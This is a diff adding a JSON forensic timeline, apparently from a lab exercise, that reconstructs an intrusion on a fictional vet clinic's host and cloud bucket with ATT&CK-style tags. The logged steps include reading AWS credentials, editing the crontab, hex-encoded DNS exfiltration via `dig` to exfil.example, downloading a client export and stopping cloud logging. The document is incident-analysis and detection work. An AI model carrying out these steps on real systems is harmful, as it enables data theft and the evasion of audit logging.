@@ -1,0 +1,134 @@
+[
+ {
+  "t": "2026-11-04T20:59:55+00:00",
+  "src": "cloud_recording.jsonl:1",
+  "what": "AKIDLABSETUP0002 PUT /examplevet-backups",
+  "tech": ""
+ },
+ {
+  "t": "2026-11-04T20:59:55+00:00",
+  "src": "cloud_recording.jsonl:2",
+  "what": "AKIDLABSETUP0002 PUT /examplevet-trail",
+  "tech": ""
+ },
+ {
+  "t": "2026-11-04T20:59:55+00:00",
+  "src": "cloud_recording.jsonl:3",
+  "what": "AKIDLABSETUP0002 PUT /examplevet-backups/exports/clients-2026-10.csv",
+  "tech": ""
+ },
+ {
+  "t": "2026-11-04T20:59:55+00:00",
+  "src": "cloud_recording.jsonl:4",
+  "what": "AKIDLABSETUP0002 CreateTrail",
+  "tech": ""
+ },
+ {
+  "t": "2026-11-04T20:59:55+00:00",
+  "src": "cloud_recording.jsonl:5",
+  "what": "AKIDLABSETUP0002 StartLogging",
+  "tech": ""
+ },
+ {
+  "t": "2026-11-04T20:59:59.059000+00:00",
+  "src": "sshd.log:6 + audit (ppid 252)",
+  "what": "SSH login vetadmin from 127.0.0.77 port 33199, key ED25519 SHA256:fHlRg\u2026",
+  "tech": "T1078"
+ },
+ {
+  "t": "2026-11-04T20:59:59.063000+00:00",
+  "src": "audit-admin_exec.txt (pid 256, session port 33199)",
+  "what": "ls -a /home/vetadmin ",
+  "tech": "T1083"
+ },
+ {
+  "t": "2026-11-04T21:00:01.071000+00:00",
+  "src": "audit-admin_exec.txt (pid 260, session port 33199)",
+  "what": "cat /home/vetadmin/.aws/credentials ",
+  "tech": "T1552.001"
+ },
+ {
+  "t": "2026-11-04T21:00:01.071000+00:00",
+  "src": "audit-cred_read.txt",
+  "what": "/usr/bin/cat \u2192 /home/vetadmin/.aws/credentials",
+  "tech": "T1552.001"
+ },
+ {
+  "t": "2026-11-04T21:00:03.075000+00:00",
+  "src": "audit-admin_exec.txt (pid 266, session port 33199)",
+  "what": "crontab - ",
+  "tech": "T1053.003"
+ },
+ {
+  "t": "2026-11-04T21:00:03.075000+00:00",
+  "src": "audit-admin_exec.txt (pid 267, session port ?)",
+  "what": "crontab -l ",
+  "tech": "T1053.003"
+ },
+ {
+  "t": "2026-11-04T21:00:06.991000+00:00",
+  "src": "sshd.log:15 + audit (ppid 274)",
+  "what": "SSH login vetadmin from 127.0.0.77 port 56355, key ED25519 SHA256:fHlRg\u2026",
+  "tech": "T1078"
+ },
+ {
+  "t": "2026-11-04T21:00:06.991000+00:00",
+  "src": "audit-admin_exec.txt (pid 276, session port 56355)",
+  "what": "dig +short +tries=1 +time=1 @127.0.0.2 636c69656e7473.exfil.example ",
+  "tech": "T1048.003"
+ },
+ {
+  "t": "2026-11-04T21:00:07+00:00",
+  "src": "dns.log:5",
+  "what": "query 636c69656e7473.exfil.example from 127.0.0.1 (label decodes to 'clients')",
+  "tech": "T1048.003"
+ },
+ {
+  "t": "2026-11-04T21:00:07+00:00",
+  "src": "dns.log:7",
+  "what": "query 2d323032362d.exfil.example from 127.0.0.1 (label decodes to '-2026-')",
+  "tech": "T1048.003"
+ },
+ {
+  "t": "2026-11-04T21:00:07+00:00",
+  "src": "dns.log:9",
+  "what": "query 31302e637376.exfil.example from 127.0.0.1 (label decodes to '10.csv')",
+  "tech": "T1048.003"
+ },
+ {
+  "t": "2026-11-04T21:00:07.287000+00:00",
+  "src": "audit-admin_exec.txt (pid 283, session port 56355)",
+  "what": "dig +short +tries=1 +time=1 @127.0.0.2 2d323032362d.exfil.example ",
+  "tech": "T1048.003"
+ },
+ {
+  "t": "2026-11-04T21:00:07.307000+00:00",
+  "src": "audit-admin_exec.txt (pid 288, session port 56355)",
+  "what": "dig +short +tries=1 +time=1 @127.0.0.2 31302e637376.exfil.example ",
+  "tech": "T1048.003"
+ },
+ {
+  "t": "2026-11-04T21:00:10+00:00",
+  "src": "cloud_recording.jsonl:6",
+  "what": "AKIDLABEXAMPLE0001 GET /",
+  "tech": "T1530"
+ },
+ {
+  "t": "2026-11-04T21:00:10+00:00",
+  "src": "cloud_recording.jsonl:7",
+  "what": "AKIDLABEXAMPLE0001 GET /examplevet-backups",
+  "tech": "T1530"
+ },
+ {
+  "t": "2026-11-04T21:00:10+00:00",
+  "src": "cloud_recording.jsonl:8",
+  "what": "AKIDLABEXAMPLE0001 GET /examplevet-backups/exports/clients-2026-10.csv",
+  "tech": "T1530"
+ },
+ {
+  "t": "2026-11-04T21:00:13+00:00",
+  "src": "cloud_recording.jsonl:9",
+  "what": "AKIDLABEXAMPLE0001 StopLogging",
+  "tech": "T1685.002"
+ }
+]
